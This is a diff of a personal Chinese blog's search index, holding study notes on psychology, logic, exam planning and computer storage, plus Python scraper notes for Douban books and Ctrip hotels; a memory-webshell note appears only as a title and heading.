-<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
-<li><strong>决策</strong>：长远的目光</li>
-</ol>
-<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
-<li>每日复盘—— 书面笔记</li>
-<li>每日数字记录 —— 书面笔记</li>
-<li>书面思考 —— 「内存配合读写磁盘」</li>
-<li>定期总结归纳 —— 电子笔记</li>
-</ul>
-]]></content>
-      <categories>
-        <category>自我思考</category>
-      </categories>
-      <tags>
-        <tag>认知训练</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>内存马学习笔记（二）</title>
     <url>/2024/03/17/%E5%86%85%E5%AD%98%E9%A9%AC%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0%EF%BC%88%E4%BA%8C%EF%BC%89/</url>
     <content><![CDATA[<h1 id="内存马学习笔记（二）"><a href="#内存马学习笔记（二）" class="headerlink" title="内存马学习笔记（二）"></a>内存马学习笔记（二）</h1><h2 id="severlet内存马"><a href="#severlet内存马" class="headerlink" title="severlet内存马"></a>severlet内存马</h2><p>还是那两句话</p>
@@ -1280,82 +1251,32 @@
       </tags>
   </entry>
   <entry>
-    <title>思考快与慢</title>
-    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
-    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
-<li>两个概念：</li>
-</ol>
-<ul>
-<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
-<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
+    <title>强化大脑</title>
+    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
+    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
+<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
 </ul>
-<ol start="2">
-<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
-</li>
-<li><p>系统1：</p>
-</li>
-</ol>
-<ul>
-<li><p>快思考，无意识，即时触发</p>
-</li>
-<li><p>视觉错觉</p>
-</li>
-<li><p>记忆错觉</p>
-<ul>
-<li>反复想某个事情，大脑以为真实发生过</li>
-<li>情绪强烈时候会窄化注意力，细节偏差</li>
-<li>被后续信息”改写“原始记忆</li>
+<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
+<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
+<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
 </ul>
-</li>
-<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
-</li>
-<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
-</li>
-<li><p>启发法：</p>
-<table>
-<thead>
-<tr>
-<th align="left">代表性启发法</th>
-<th>根据事物与典型原型的相似度快速判断其归属</th>
-<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
-<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
-</tr>
-</thead>
-<tbody><tr>
-<td align="left">可得性启发法</td>
-<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
-<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
-<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
-</tr>
-</tbody></table>
-</li>
-<li><p>因果性直觉：大脑自动把片段连成故事</p>
-</li>
-<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
-</li>
-</ul>
-<ol start="4">
-<li>系统2：</li>
+<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
+<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
+<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
+<li><strong>决策</strong>：长远的目光</li>
 </ol>
-<ul>
-<li>心流模式就是进入系统2模式</li>
-<li>紧张的时候更多使用系统2</li>
-</ul>
-<ol start="5">
-<li>系统1和系统2：</li>
-</ol>
-<ul>
-<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
-<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
-<li>系统1存数据，系统2检索分析</li>
-<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
+<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
+<li>每日复盘—— 书面笔记</li>
+<li>每日数字记录 —— 书面笔记</li>
+<li>书面思考 —— 「内存配合读写磁盘」</li>
+<li>定期总结归纳 —— 电子笔记</li>
 </ul>
 ]]></content>
       <categories>
-        <category>学习</category>
+        <category>自我思考</category>
       </categories>
       <tags>
-        <tag>思考快与慢</tag>
+        <tag>认知训练</tag>
       </tags>
   </entry>
   <entry>
@@ -1540,6 +1461,85 @@
       </tags>
   </entry>
   <entry>
+    <title>思考快与慢</title>
+    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
+    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
+<li>两个概念：</li>
+</ol>
+<ul>
+<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
+<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
+</ul>
+<ol start="2">
+<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
+</li>
+<li><p>系统1：</p>
+</li>
+</ol>
+<ul>
+<li><p>快思考，无意识，即时触发</p>
+</li>
+<li><p>视觉错觉</p>
+</li>
+<li><p>记忆错觉</p>
+<ul>
+<li>反复想某个事情，大脑以为真实发生过</li>
+<li>情绪强烈时候会窄化注意力，细节偏差</li>
+<li>被后续信息”改写“原始记忆</li>
+</ul>
+</li>
+<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
+</li>
+<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
+</li>
+<li><p>启发法：</p>
+<table>
+<thead>
+<tr>
+<th align="left">代表性启发法</th>
+<th>根据事物与典型原型的相似度快速判断其归属</th>
+<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
+<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">可得性启发法</td>
+<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
+<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
+<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
+</tr>
+</tbody></table>
+</li>
+<li><p>因果性直觉：大脑自动把片段连成故事</p>
+</li>
+<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
+</li>
+</ul>
+<ol start="4">
+<li>系统2：</li>
+</ol>
+<ul>
+<li>心流模式就是进入系统2模式</li>
+<li>紧张的时候更多使用系统2</li>
+</ul>
+<ol start="5">
+<li>系统1和系统2：</li>
+</ol>
+<ul>
+<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
+<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
+<li>系统1存数据，系统2检索分析</li>
+<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
+</ul>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>思考快与慢</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>携程酒店数据爬虫笔记</title>
     <url>/2025/07/11/%E6%90%BA%E7%A8%8B%E9%85%92%E5%BA%97%E6%95%B0%E6%8D%AE%E7%88%AC%E8%99%AB/</url>
     <content><![CDATA[<h1 id="携程酒店数据爬虫笔记（附源码）"><a href="#携程酒店数据爬虫笔记（附源码）" class="headerlink" title="携程酒店数据爬虫笔记（附源码）"></a>携程酒店数据爬虫笔记（附源码）</h1><h2 id="项目概述"><a href="#项目概述" class="headerlink" title="项目概述"></a>项目概述</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line">dp = ChromiumPage() <span class="comment"># 启动无头浏览器</span></span><br><span class="line"></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>) <span class="comment"># 监听指定API请求</span></span><br></pre></td></tr></table></figure>
@@ -1562,115 +1562,24 @@
       </tags>
   </entry>
   <entry>
-    <title>简单逻辑学</title>
-    <url>/2025/10/15/%E7%AE%80%E5%8D%95%E9%80%BB%E8%BE%91%E5%AD%A6/</url>
-    <content><![CDATA[<h4 id="简单逻辑学"><a href="#简单逻辑学" class="headerlink" title="简单逻辑学"></a>简单逻辑学</h4><ol>
-<li><p>前提了解</p>
-<ul>
-<li>没有相同的叶子，每个场景都有特殊性，要时常分析</li>
-<li>事物的存在都有根源</li>
-<li>事物都有对错，灰色地带只是真相不能被清晰确认</li>
-<li>逻辑生于常识，高于常识</li>
-<li>不要一直怀疑</li>
-</ul>
+    <title>认知的更新</title>
+    <url>/2026/12/16/%E8%AE%A4%E7%9F%A5%E7%9A%84%E6%9B%B4%E6%96%B0/</url>
+    <content><![CDATA[<h1 id="认知的更新"><a href="#认知的更新" class="headerlink" title="认知的更新"></a>认知的更新</h1><ul>
+<li><p>不要道听途说跟风信息，大多数人还是没有本科学历的，真正有学历学历好的人也不会贩卖焦虑，你不仅要看信息占比高低，也要看数据来源是否有质量</p>
 </li>
-<li><p>对逻辑整体理解</p>
-<ul>
-<li>逻辑是对思想的剖析</li>
-<li>逻辑是为了发现真相，在这之前要解放我们的思想，找寻真相的各种可能性</li>
-<li>推理为了证明事实</li>
-</ul>
+<li><p>喜欢看新奇的角度，发散思维的，喜欢看有逻辑有框架的书</p>
 </li>
-<li><ul>
-<li>演绎论证：a-&gt;b b-&gt;c</li>
-<li>归纳论证：eg:抽样做实验得出普遍性规律</li>
-</ul>
+<li><p>复盘太多-&gt;坏处：把复杂还在变化的事情压成结论-&gt;有效总结：具体，可修正的总结，能有下一步行动计划</p>
 </li>
-<li><p>定义术语：将定义的术语放入一个相近的类别中，与其同类有什么不同特性</p>
+<li><p>归纳总结穿成线就可以，不需要有固定格式</p>
 </li>
-<li><p>论证妙招：真实的前提不一定有效，要找给与结论最大支持的</p>
-</li>
-<li><p>推理的前提要真实，不然可能会有”结论为真的情况下，前提才为真“的情况</p>
-</li>
-<li><p>稻草人谬误</p>
-<ul>
-<li><strong>原论点</strong>：“我们应该增加对公立教育的投资。”</li>
-<li><strong>稻草人谬误式的曲解</strong>：“对方认为只要无休止地砸钱就能解决所有教育问题，这完全是不切实际的天真想法！”</li>
-<li><strong>分析</strong>：曲解者将“增加投资”这一具体建议，歪曲为“无休止地砸钱就能解决所有问题”这种极端且愚蠢的观点，然后加以攻击。他击倒的是自己树立的“稻草人”，而非“增加投资”这个真实论点。</li>
-</ul>
-</li>
-<li><p>先例不能指导或者决定未来行为，已完成的行为只有历史意义</p>
-<ul>
-<li>”他们先做了，所以我们要以牙还牙“，如果他们做的是错的，我们的行为就成了一种报复。双方都是错的，不能是这种行为变成对的。</li>
-</ul>
-</li>
-<li><p>分析的目的不是简单的知道事物是由哪些部分组成的，而是弄清这些组成部分是如何相互联系、相互作用成为主体的</p>
-</li>
-<li><p>整体&gt;&gt;部分总和。如果充分了解本质，那么将分解的时钟零件组合起来仍是时钟。</p>
-<ul>
-<li><p>延申</p>
-<ul>
-<li><p>了解人不是简单的性格相加，要整体理解.eg:情急之下会说话冲，急躁是关心别人的体现。</p>
-</li>
-<li><blockquote>
-<p>性格：天生的，例如mbti</p>
-<p>品格：后天养成的，善良，诚实，守信</p>
-</blockquote>
-</li>
-<li><p>关系不是一方作用，而是双方的化学反应</p>
-</li>
-</ul>
-</li>
-</ul>
-</li>
-</ol>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>简单逻辑学</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>考研 / 考公路径梳理</title>
-    <url>/2026/12/15/%E8%80%83%E7%A0%94%E8%80%83%E5%85%AC%E8%B7%AF%E5%BE%84%E6%A2%B3%E7%90%86/</url>
-    <content><![CDATA[<h1 id="考研-考公路径梳理"><a href="#考研-考公路径梳理" class="headerlink" title="考研 &#x2F; 考公路径梳理"></a>考研 &#x2F; 考公路径梳理</h1><blockquote>
-<p>一思一羽化，千思赴星河</p>
-<p>思考本就是一次次蜕化</p>
-</blockquote>
-<h2 id="一、当前状态"><a href="#一、当前状态" class="headerlink" title="一、当前状态"></a>一、当前状态</h2><p>对要不要考研究生而感到迷茫。</p>
-<h2 id="二、最终目标"><a href="#二、最终目标" class="headerlink" title="二、最终目标"></a>二、最终目标</h2><p>首先确定最终目标：我是要考公的。</p>
-<p>原因：</p>
-<ul>
-<li>想要一个相对自由的时间</li>
-<li>有比较稳定的薪资</li>
-</ul>
-<h2 id="三、读研的初心"><a href="#三、读研的初心" class="headerlink" title="三、读研的初心"></a>三、读研的初心</h2><ul>
-<li><p>多体验一下人生。读研、读书它本身就是对人有益的，我并非只想获得功名利禄。</p>
-</li>
-<li><p>读研后可以入党走选调生，考研后再考公会更兜底</p>
-</li>
-</ul>
-<h2 id="四、出现的问题"><a href="#四、出现的问题" class="headerlink" title="四、出现的问题"></a>四、出现的问题</h2><p>精力可能不够。</p>
-<p>完成在大学的时间进入深入学习，又进行行测申论学习。</p>
-<h2 id="五、目前的打算"><a href="#五、目前的打算" class="headerlink" title="五、目前的打算"></a>五、目前的打算</h2><ul>
-<li>第一年：深入科研</li>
-<li>第二年：开始备考一些计算的问题</li>
-<li>考试前：备考那些需要背诵的</li>
-</ul>
-<h2 id="六、整体需求"><a href="#六、整体需求" class="headerlink" title="六、整体需求"></a>六、整体需求</h2><p>整体需求偏向于精神需求高，就是需要：</p>
-<ul>
-<li>多学知识</li>
-<li>多创造</li>
-<li>多经历</li>
 </ul>
 ]]></content>
       <categories>
         <category>自我思考</category>
       </categories>
       <tags>
-        <tag>考研考公</tag>
+        <tag>认知的更新</tag>
       </tags>
   </entry>
   <entry>
@@ -1763,9 +1672,80 @@
       </tags>
   </entry>
   <entry>
-    <title>存储系统（第三章）</title>
+    <title>简单逻辑学</title>
+    <url>/2025/10/15/%E7%AE%80%E5%8D%95%E9%80%BB%E8%BE%91%E5%AD%A6/</url>
+    <content><![CDATA[<h4 id="简单逻辑学"><a href="#简单逻辑学" class="headerlink" title="简单逻辑学"></a>简单逻辑学</h4><ol>
+<li><p>前提了解</p>
+<ul>
+<li>没有相同的叶子，每个场景都有特殊性，要时常分析</li>
+<li>事物的存在都有根源</li>
+<li>事物都有对错，灰色地带只是真相不能被清晰确认</li>
+<li>逻辑生于常识，高于常识</li>
+<li>不要一直怀疑</li>
+</ul>
+</li>
+<li><p>对逻辑整体理解</p>
+<ul>
+<li>逻辑是对思想的剖析</li>
+<li>逻辑是为了发现真相，在这之前要解放我们的思想，找寻真相的各种可能性</li>
+<li>推理为了证明事实</li>
+</ul>
+</li>
+<li><ul>
+<li>演绎论证：a-&gt;b b-&gt;c</li>
+<li>归纳论证：eg:抽样做实验得出普遍性规律</li>
+</ul>
+</li>
+<li><p>定义术语：将定义的术语放入一个相近的类别中，与其同类有什么不同特性</p>
+</li>
+<li><p>论证妙招：真实的前提不一定有效，要找给与结论最大支持的</p>
+</li>
+<li><p>推理的前提要真实，不然可能会有”结论为真的情况下，前提才为真“的情况</p>
+</li>
+<li><p>稻草人谬误</p>
+<ul>
+<li><strong>原论点</strong>：“我们应该增加对公立教育的投资。”</li>
+<li><strong>稻草人谬误式的曲解</strong>：“对方认为只要无休止地砸钱就能解决所有教育问题，这完全是不切实际的天真想法！”</li>
+<li><strong>分析</strong>：曲解者将“增加投资”这一具体建议，歪曲为“无休止地砸钱就能解决所有问题”这种极端且愚蠢的观点，然后加以攻击。他击倒的是自己树立的“稻草人”，而非“增加投资”这个真实论点。</li>
+</ul>
+</li>
+<li><p>先例不能指导或者决定未来行为，已完成的行为只有历史意义</p>
+<ul>
+<li>”他们先做了，所以我们要以牙还牙“，如果他们做的是错的，我们的行为就成了一种报复。双方都是错的，不能是这种行为变成对的。</li>
+</ul>
+</li>
+<li><p>分析的目的不是简单的知道事物是由哪些部分组成的，而是弄清这些组成部分是如何相互联系、相互作用成为主体的</p>
+</li>
+<li><p>整体&gt;&gt;部分总和。如果充分了解本质，那么将分解的时钟零件组合起来仍是时钟。</p>
+<ul>
+<li><p>延申</p>
+<ul>
+<li><p>了解人不是简单的性格相加，要整体理解.eg:情急之下会说话冲，急躁是关心别人的体现。</p>
+</li>
+<li><blockquote>
+<p>性格：天生的，例如mbti</p>
+<p>品格：后天养成的，善良，诚实，守信</p>
+</blockquote>
+</li>
+<li><p>关系不是一方作用，而是双方的化学反应</p>
+</li>
+</ul>
+</li>
+</ul>
+</li>
+</ol>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>简单逻辑学</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>计组_第三章__存储系统</title>
     <url>/2026/12/24/%E8%AE%A1%E7%BB%84_%E7%AC%AC%E4%B8%89%E7%AB%A0_%E5%AD%98%E5%82%A8%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<h1 id="存储系统-上（第三章）"><a href="#存储系统-上（第三章）" class="headerlink" title="存储系统_上（第三章）"></a>存储系统_上（第三章）</h1><h2 id="一、第三章的两条主线"><a href="#一、第三章的两条主线" class="headerlink" title="一、第三章的两条主线"></a>一、第三章的两条主线</h2><p>口述开宗明义地把整章拆成两步，这是理解全章的骨架：</p>
+    <content><![CDATA[<h1 id="计组-第三章-存储系统"><a href="#计组-第三章-存储系统" class="headerlink" title="计组_第三章__存储系统"></a>计组_第三章__存储系统</h1><h2 id="一、第三章的两条主线"><a href="#一、第三章的两条主线" class="headerlink" title="一、第三章的两条主线"></a>一、第三章的两条主线</h2><p>口述开宗明义地把整章拆成两步，这是理解全章的骨架：</p>
 <table>
 <thead>
 <tr>
@@ -2499,24 +2479,82 @@
       </tags>
   </entry>
   <entry>
-    <title>认知的更新</title>
-    <url>/2026/12/16/%E8%AE%A4%E7%9F%A5%E7%9A%84%E6%9B%B4%E6%96%B0/</url>
-    <content><![CDATA[<h1 id="认知的更新"><a href="#认知的更新" class="headerlink" title="认知的更新"></a>认知的更新</h1><ul>
-<li><p>不要道听途说跟风信息，大多数人还是没有本科学历的，真正有学历学历好的人也不会贩卖焦虑，你不仅要看信息占比高低，也要看数据来源是否有质量</p>
+    <title>考研 / 考公路径梳理</title>
+    <url>/2026/12/15/%E8%80%83%E7%A0%94%E8%80%83%E5%85%AC%E8%B7%AF%E5%BE%84%E6%A2%B3%E7%90%86/</url>
+    <content><![CDATA[<h1 id="考研-考公路径梳理"><a href="#考研-考公路径梳理" class="headerlink" title="考研 &#x2F; 考公路径梳理"></a>考研 &#x2F; 考公路径梳理</h1><blockquote>
+<p>一思一羽化，千思赴星河</p>
+<p>思考本就是一次次蜕化</p>
+</blockquote>
+<h2 id="一、当前状态"><a href="#一、当前状态" class="headerlink" title="一、当前状态"></a>一、当前状态</h2><p>对要不要考研究生而感到迷茫。</p>
+<h2 id="二、最终目标"><a href="#二、最终目标" class="headerlink" title="二、最终目标"></a>二、最终目标</h2><p>首先确定最终目标：我是要考公的。</p>
+<p>原因：</p>
+<ul>
+<li>想要一个相对自由的时间</li>
+<li>有比较稳定的薪资</li>
+</ul>
+<h2 id="三、读研的初心"><a href="#三、读研的初心" class="headerlink" title="三、读研的初心"></a>三、读研的初心</h2><ul>
+<li><p>多体验一下人生。读研、读书它本身就是对人有益的，我并非只想获得功名利禄。</p>
 </li>
-<li><p>喜欢看新奇的角度，发散思维的，喜欢看有逻辑有框架的书</p>
+<li><p>读研后可以入党走选调生，考研后再考公会更兜底</p>
 </li>
-<li><p>复盘太多-&gt;坏处：把复杂还在变化的事情压成结论-&gt;有效总结：具体，可修正的总结，能有下一步行动计划</p>
-</li>
-<li><p>归纳总结穿成线就可以，不需要有固定格式</p>
-</li>
+</ul>
+<h2 id="四、出现的问题"><a href="#四、出现的问题" class="headerlink" title="四、出现的问题"></a>四、出现的问题</h2><p>精力可能不够。</p>
+<p>完成在大学的时间进入深入学习，又进行行测申论学习。</p>
+<h2 id="五、目前的打算"><a href="#五、目前的打算" class="headerlink" title="五、目前的打算"></a>五、目前的打算</h2><ul>
+<li>第一年：深入科研</li>
+<li>第二年：开始备考一些计算的问题</li>
+<li>考试前：备考那些需要背诵的</li>
+</ul>
+<h2 id="六、整体需求"><a href="#六、整体需求" class="headerlink" title="六、整体需求"></a>六、整体需求</h2><p>整体需求偏向于精神需求高，就是需要：</p>
+<ul>
+<li>多学知识</li>
+<li>多创造</li>
+<li>多经历</li>
 </ul>
 ]]></content>
       <categories>
         <category>自我思考</category>
       </categories>
       <tags>
-        <tag>认知的更新</tag>
+        <tag>考研考公</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>豆瓣图书爬虫学习笔记</title>
+    <url>/2025/07/11/%E8%B1%86%E7%93%A3%E5%9B%BE%E4%B9%A6%E7%88%AC%E8%99%AB%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/</url>
+    <content><![CDATA[<h1 id="豆瓣图书爬虫学习笔记（附源码）"><a href="#豆瓣图书爬虫学习笔记（附源码）" class="headerlink" title="豆瓣图书爬虫学习笔记（附源码）"></a>豆瓣图书爬虫学习笔记（附源码）</h1><p>从豆瓣图书按标签分类爬取图书信息，保存到CSV文件并存储到MySQL数据库。</p>
+<h2 id="依赖"><a href="#依赖" class="headerlink" title="依赖"></a>依赖</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"><span class="keyword">import</span> json</span><br><span class="line"><span class="keyword">import</span> os</span><br><span class="line"><span class="keyword">import</span> time</span><br><span class="line"><span class="keyword">import</span> pandas <span class="keyword">as</span> pd  <span class="comment"># 数据处理</span></span><br><span class="line"><span class="keyword">import</span> pymysql       <span class="comment"># MySQL操作</span></span><br><span class="line"><span class="keyword">import</span> requests      <span class="comment"># HTTP请求</span></span><br><span class="line"><span class="keyword">import</span> re            <span class="comment"># 正则表达式</span></span><br><span class="line"><span class="keyword">from</span> lxml <span class="keyword">import</span> etree  <span class="comment"># XML/HTML解析</span></span><br></pre></td></tr></table></figure>
+
+<h2 id="Spider类"><a href="#Spider类" class="headerlink" title="Spider类"></a>Spider类</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">class</span> <span class="title class_">spider</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self, page, tag</span>):</span><br><span class="line">        <span class="comment"># 构造目标URL: https://book.douban.com/tag/&#123;tag&#125;?start=&#123;page&#125;&amp;type=T</span></span><br><span class="line">        <span class="variable language_">self</span>.page = page * <span class="number">20</span></span><br><span class="line">        <span class="variable language_">self</span>.tag = tag</span><br><span class="line">        <span class="variable language_">self</span>.url = <span class="string">f&quot;https://book.douban.com/tag/<span class="subst">&#123;self.tag&#125;</span>?start=<span class="subst">&#123;self.page&#125;</span>&amp;type=T&quot;</span></span><br><span class="line">        <span class="variable language_">self</span>.headers = &#123;...&#125;  <span class="comment"># 包含cookie的请求头</span></span><br></pre></td></tr></table></figure>
+
+<p>对每个详情页解析:</p>
+<ul>
+<li>标题：<code>//span[@property=&quot;v:itemreviewed&quot;]/text()</code></li>
+<li>作者：<code>//div[@id=&quot;info&quot;]/span[1]/a/text()</code></li>
+<li>封面：<code>//img[@rel=&quot;v:photo&quot;]/@src</code></li>
+<li>出版年份：使用正则<code>(\d&#123;4&#125;-\d&#123;1,2&#125;)</code></li>
+<li>价格：正则匹配<code>(\d+)\.\d+元?</code></li>
+<li>评分：<code>//strong[@property=&quot;v:average&quot;]/text()</code></li>
+<li>评论：JSON格式存储评论时间和内容</li>
+</ul>
+<hr>
+<h2 id="Data类-数据库操作"><a href="#Data类-数据库操作" class="headerlink" title="Data类 - 数据库操作"></a>Data类 - 数据库操作</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">class</span> <span class="title class_">data</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="comment"># MySQL连接配置</span></span><br><span class="line">        <span class="variable language_">self</span>.conn = pymysql.connect(</span><br><span class="line">            host=<span class="string">&#x27;127.0.0.1&#x27;</span>,</span><br><span class="line">            user=<span class="string">&#x27;root&#x27;</span>,</span><br><span class="line">            password=<span class="string">&#x27;1111&#x27;</span>,</span><br><span class="line">            database=<span class="string">&#x27;spider&#x27;</span></span><br><span class="line">        )</span><br></pre></td></tr></table></figure>
+
+<h2 id="主程序流程"><a href="#主程序流程" class="headerlink" title="主程序流程"></a>主程序流程</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> __name__==<span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    tags = [<span class="string">&#x27;小说&#x27;</span>, <span class="string">&#x27;文学&#x27;</span>]  <span class="comment"># 目标标签</span></span><br><span class="line">    page = <span class="number">2</span>               <span class="comment"># 每个标签爬取2页</span></span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 创建爬虫实例</span></span><br><span class="line">    newspider = spider(<span class="number">0</span>,<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 分标签分页爬取</span></span><br><span class="line">    <span class="keyword">for</span> tag <span class="keyword">in</span> tags:</span><br><span class="line">        time.sleep(<span class="number">10</span>)  <span class="comment"># 防封策略</span></span><br><span class="line">        <span class="keyword">for</span> page_num <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>, page+<span class="number">1</span>):</span><br><span class="line">            spider_ins = spider(page_num, tag)</span><br><span class="line">            spider_ins.csv_init()</span><br><span class="line">            spider_ins.get_detail(tag)</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 写入数据库</span></span><br><span class="line">    db = data()</span><br><span class="line">    db.write_to_database(<span class="string">&#x27;./temp.csv&#x27;</span>)</span><br></pre></td></tr></table></figure>
+
+<hr>
+<h2 id="数据库设计"><a href="#数据库设计" class="headerlink" title="数据库设计"></a>数据库设计</h2><figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">CREATE TABLE</span> IF <span class="keyword">NOT</span> <span class="keyword">EXISTS</span> book (</span><br><span class="line">    b_id <span class="type">INT</span>(<span class="number">10</span>) AUTO_INCREMENT <span class="keyword">PRIMARY KEY</span>,</span><br><span class="line">    tag <span class="type">VARCHAR</span>(<span class="number">20</span>),</span><br><span class="line">    title <span class="type">VARCHAR</span>(<span class="number">200</span>),</span><br><span class="line">    author <span class="type">VARCHAR</span>(<span class="number">100</span>),</span><br><span class="line">    <span class="keyword">year</span> <span class="type">CHAR</span>(<span class="number">10</span>),</span><br><span class="line">    cover <span class="type">VARCHAR</span>(<span class="number">300</span>),</span><br><span class="line">    rate <span class="type">FLOAT</span>,</span><br><span class="line">    price <span class="type">VARCHAR</span>(<span class="number">20</span>),</span><br><span class="line">    comment JSON,  <span class="comment">-- 存储JSON格式评论数据</span></span><br><span class="line">    crawl_time <span class="type">TIMESTAMP</span> <span class="keyword">DEFAULT</span> <span class="built_in">CURRENT_TIMESTAMP</span></span><br><span class="line">) ENGINE<span class="operator">=</span>InnoDB <span class="keyword">DEFAULT</span> CHARSET<span class="operator">=</span>utf8mb4;</span><br></pre></td></tr></table></figure>
+
+<h2 id="详细代码"><a href="#详细代码" class="headerlink" title="详细代码"></a>详细代码</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"><span class="keyword">import</span> json</span><br><span class="line"><span class="keyword">import</span> os</span><br><span class="line"><span class="keyword">import</span> time</span><br><span class="line"><span class="keyword">import</span> pandas <span class="keyword">as</span> pd</span><br><span class="line"><span class="keyword">import</span> pymysql</span><br><span class="line"><span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">import</span> re</span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> lxml <span class="keyword">import</span> etree</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">spider</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span 